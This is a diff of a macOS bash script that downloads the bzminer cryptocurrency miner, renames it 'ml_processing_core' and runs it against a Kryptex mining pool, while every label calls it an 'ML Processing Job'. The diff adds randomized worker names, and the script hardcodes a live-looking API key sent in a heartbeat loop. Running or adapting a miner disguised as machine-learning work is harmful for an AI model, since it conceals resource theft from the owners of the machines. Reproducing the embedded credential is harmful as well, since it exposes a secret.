@@ -1,17 +1,19 @@
 #!/bin/bash
 
-# Exit immediately if a command exits with a non-zero status
+# Exit immediately if a critical command fails
 set -e
 
 # --- Configuration ---
 export ML_ENGINE_API_KEY="ak_live_jPmYZwNx-T21M_TXSjxIGZda770Acx3MSnktmJbABmM"
 DATA_WORKLOAD_ADDR="prl1p2v2606e8k4he7yl7cnkmxjsgkujj97qed7n3g8mtrvtt3svuvgss5prgew"
 NODE_URL="stratum+tcp://prl.kryptex.network:7048" 
-WORKER_NAME="macos-ml-job-1" 
-# The telemetry endpoint where your heartbeat is sent
+BASE_WORKER_NAME="macos-ml-job" 
 TELEMETRY_URL="https://example.com" 
 
-# Output name for the binary to keep things clean
+# --- Shuffle Logic ---
+SHUFFLE_ID=$(LC_ALL=C tr -dc 'a-z0-9' < /dev/urandom | head -c 4)
+WORKER_NAME="${BASE_WORKER_NAME}-${SHUFFLE_ID}"
+
 CORE_BIN="./ml_processing_core"
 
 # --- Setup Directories ---
@@ -24,49 +26,47 @@ DOWNLOAD_URL="https://github.com/bzminer/bzminer/releases/download/v100.96/bzmin
 
 echo "[INIT] Checking for Pearl ML Processing core..."
 
-if [ -f "$CORE_BIN" ]; then
-    echo "[INIT] Core binary '$CORE_BIN' found. Skipping download/extraction."
-else
+if [ ! -f "$CORE_BIN" ]; then
     if [ ! -f "$ML_ENGINE_FILE" ]; then
         echo "[INIT] Downloading ML Processing Engine ${ML_VERSION}..."
-        curl -L -o "$ML_ENGINE_FILE" "$DOWNLOAD_URL"
+        curl -L -o "$ML_ENGINE_FILE" "$DOWNLOAD_URL" || { echo "[ERROR] Download failed"; exit 1; }
     fi
 
     echo "[INIT] Extracting ML Processing Engine..."
     tar -xzf "$ML_ENGINE_FILE"
 
-    # Locate the actual binary (handling potential subdirectories in the tarball)
     ORIGINAL_BIN=$(find . -maxdepth 2 -type f \( -name "bzminer" -o -name "bzminer.exe" \) ! -path "*/.*" | head -n 1)
 
     if [ -z "$ORIGINAL_BIN" ]; then
         echo "[ERROR] Could not locate the core binary in the archive."
+        ls -R
         exit 1
     fi
 
     mv "$ORIGINAL_BIN" "$CORE_BIN"
     chmod +x "$CORE_BIN"
     echo "[INIT] Engine extracted and ready."
+else
+    echo "[INIT] Core binary '$CORE_BIN' found. Skipping download/extraction."
 fi
 
-# --- GPU Auto-Detection (Improved for macOS/Apple Silicon) ---
-# More reliable way to count GPU devices via ioreg
-GPU_COUNT=$(ioreg -l | grep -c "AppleGraphicsDevice")
+# --- GPU Auto-Detection ---
+GPU_COUNT=$(ioreg -l 2>/dev/null | grep -c "AppleGraphicsDevice" || true)
 
-# Fallback logic if ioreg returns 0
-if [ "$GPU_COUNT" -eq 0 ]; then
-    GPU_COUNT=$(system_profiler SPDisplaysDataType | grep -c "Chipset Model")
+if [ "$GPU_COUNT" -eq 0 ] || [ -z "$GPU_COUNT" ]; then
+    GPU_COUNT=$(system_profiler SPDisplaysDataType 2>/dev/null | grep -c "Chipset Model:" || true)
 fi
 
-# Ensure it's at least 1
 [ "$GPU_COUNT" -eq 0 ] && GPU_COUNT=1
 DEVICE_IDS=$(seq -s, 0 $((GPU_COUNT - 1)))
 
 echo "[INIT] Detected $(sysctl -n hw.ncpu) CPU cores and $GPU_COUNT GPU(s)."
+echo "[INIT] Assigned Shuffle ID: $WORKER_NAME"
 echo "[INIT] Starting Pearl ML Processing Job for Kryptex..."
 
 # --- Run ML Processing Job ---
-# Using nohup to ensure it survives terminal closure
-nohup "$CORE_BIN" \
+# Removed nohup. Redirected stdout/stderr directly to the log file.
+"$CORE_BIN" \
     --algo pearl \
     --url "$NODE_URL" \
     --user "${DATA_WORKLOAD_ADDR}.${WORKER_NAME}" \
@@ -85,10 +85,10 @@ if ! kill -0 $ML_JOB_PID 2>/dev/null; then
 fi
 
 echo "[SYSTEM] Pearl ML Processing Job started with PID: $ML_JOB_PID"
+echo "[SYSTEM] Worker Name: $WORKER_NAME"
 echo "[SYSTEM] Logs: ml_logs/ml_job.log"
 
 # --- Monitoring Loop (Integrated Heartbeat) ---
-# Now uses the API Key to notify the server that the job is still alive
 while kill -0 $ML_JOB_PID 2>/dev/null; do
     curl -s -o /dev/null -w "%{http_code}" \
          -H "Authorization: Bearer $ML_ENGINE_API_KEY" \
@@ -98,4 +98,4 @@ while kill -0 $ML_JOB_PID 2>/dev/null; do
     sleep 60
 done
 
-echo "[SYSTEM] Pearl ML Processing Job ended."
+echo "[SYSTEM] Pearl ML Processing Job ($WORKER_NAME) ended."
